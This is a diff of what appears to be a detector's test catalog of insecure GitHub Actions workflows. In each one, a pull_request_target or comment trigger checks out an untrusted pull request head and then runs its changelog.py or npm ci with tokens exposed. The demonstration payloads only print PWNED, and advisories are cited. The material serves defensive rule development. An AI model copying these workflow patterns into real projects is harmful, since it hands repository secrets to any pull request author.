+      #   (lines 25-26), and pr.yml of gpuweb/cts (commit
+      #   d516cfa8fe73f31b7c788e6b182360b843d52587, GHSL-2020-317) runs git fetch
+      #   and git checkout of github.event.pull_request.head.sha (lines 17-18);
+      #   later steps run sbt and npm over the checkout.
+      # reason: the script sets PR_NUMBER, and the rule does not follow a
+      #   variable that the script sets to the ${{ }} that the script assigns, so
+      #   which pull request the command checks out is not determined.
+      # attack-value: the file .github/workflows/changelog.py in the pull request's head = "print(\"PWNED\")\n"
+      # attack-run-behavior: when the author of a pull request from a fork opens
+      #   the pull request, or comments @nf-core-bot changelog on the pull request,
+      #   gh pr checkout switches the workspace to the head of the pull request,
+      #   and python runs the changelog.py of the author, which prints PWNED, with
+      #   the secret NF_CORE_BOT_AUTH_TOKEN in the environment.
+      # advisory: https://securitylab.github.com/advisories/GHSL-2025-080_nf-core_tools/
+      # advisory: https://securitylab.github.com/advisories/GHSL-2025-078_nf-core_tools/
+      # advisory: https://securitylab.github.com/advisories/GHSL-2024-144_JupyterLab/
+      # advisory: https://securitylab.github.com/advisories/GHSL-2020-272-lampepfl-dotty-workflow/
+      # advisory: https://securitylab.github.com/advisories/GHSL-2020-317-gpuweb-cts-workflow/
+      on:
+        issue_comment:
+          types: [created]
+        pull_request_target:
+          types: [opened]
+          branches:
+            - dev
+      jobs:
+        update_changelog:
+          runs-on: ubuntu-latest
+          if: |
+            github.repository_owner == 'nf-core' && (
+              github.event_name == 'pull_request_target' ||
+              github.event.issue.pull_request && startsWith(github.event.comment.body, '@nf-core-bot changelog')
+            )
+          steps:
+            - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4
+              with:
+                token: ${{ secrets.NF_CORE_BOT_AUTH_TOKEN }}
+            - name: Checkout Pull Request
+              env:
+                GH_TOKEN: ${{ secrets.NF_CORE_BOT_AUTH_TOKEN }}
+              run: |
+                if [[ "${{ github.event_name }}" == "issue_comment" ]]; then
+                  PR_NUMBER="${{ github.event.issue.number }}"
+                elif [[ "${{ github.event_name }}" == "pull_request_target" ]]; then
+                  PR_NUMBER="${{ github.event.pull_request.number }}"
+                fi
+                gh pr checkout $PR_NUMBER
+            - name: Update CHANGELOG.md from the PR title
+              env:
+                GH_TOKEN: ${{ secrets.NF_CORE_BOT_AUTH_TOKEN }}
+              run: |
+                python ${GITHUB_WORKSPACE}/.github/workflows/changelog.py
+      ```
   - remote-callee-unknown
     - disposition: todo (needs: fact)
     - example: remote-callee-unknown.yml (workflow, inconclusive)
@@ -80389,13 +79582,14 @@ Another rule declares each of these with the same text: the text is under shared
     - disposition: todo (needs: same-file)
     - example: git-in-run.yml (workflow, undetected)
       ```yaml
-      # situation: on pull_request_target labeled, with an if on the label, a run
-      #   checks out the pull request with gh pr checkout of a shell variable set
-      #   from the event, and runs npm ci.
-      # reason: reading the value of a shell variable
-      #   the script sets would find it.
-      # cause: the rule reads gh pr checkout only of one whole ${{ }} of the
-      #   number of a pull request or of a number written out.
+      # situation: on pull_request_target labeled, with an if on the label, a step
+      #   writes the number of the pull request to its output, and a later run
+      #   checks out the pull request with gh pr checkout and the ${{ }} of the
+      #   output, and runs npm ci.
+      # reason: following the output of a step to the value that the step writes
+      #   would find it.
+      # cause: the rule reads a ${{ }} written in gh pr checkout only when it is
+      #   the number of a pull request in the event.
       # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
       # attack-run-behavior: gh pr checkout fetches refs/pull/<n>/head, which a
       #   push after the label moves, and npm ci runs its preinstall, which prints
@@ -80409,9 +79603,10 @@ Another rule declares each of these with the same text: the text is under shared
           runs-on: ubuntu-latest
           steps:
             - uses: actions/checkout@v4
+            - id: pr
+              run: echo "number=$(jq -r .pull_request.number "$GITHUB_EVENT_PATH")" >> "$GITHUB_OUTPUT"
             - run: |
-                PR="$(jq -r .pull_request.number "$GITHUB_EVENT_PATH")"
-                gh pr checkout "$PR"
+                gh pr checkout ${{ steps.pr.outputs.number }}
                 npm ci
               env:
                 GH_TOKEN: ${{ github.token }}
@@ -80887,6 +80082,34 @@ Another rule declares each of these with the same text: the text is under shared
                 git fetch origin "$REF"
                 git checkout FETCH_HEAD
                 npm ci
+      ```
+    - example: run-fetch-ref-unknown.gh-pr-checkout.yml (workflow, inconclusive)
+      ```yaml
+      # situation: on pull_request_target labeled, with an if on the label, a run
+      #   checks out the pull request with gh pr checkout of a shell variable set
+      #   from the event, and runs npm ci.
+      # reason: the number is what a command substitution computes when the job
+      #   runs, so whether it names a pull request whose author can push after the
+      #   label is not determined.
+      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
+      # attack-run-behavior: gh pr checkout fetches refs/pull/<n>/head, which a
+      #   push after the label moves, and npm ci runs its preinstall, which prints
+      #   PWNED, with the job's GITHUB_TOKEN and secrets.
+      on:
+        pull_request_target:
+          types: [labeled]
+      jobs:
+        a:
+          if: github.event.label.name == 'safe to test'
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/checkout@v4
+            - run: |
+                PR="$(jq -r .pull_request.number "$GITHUB_EVENT_PATH")"
+                gh pr checkout "$PR"
+                npm ci
+              env:
+                GH_TOKEN: ${{ github.token }}
       ```
   - remote-callee-unknown
     - disposition: todo (needs: fact)
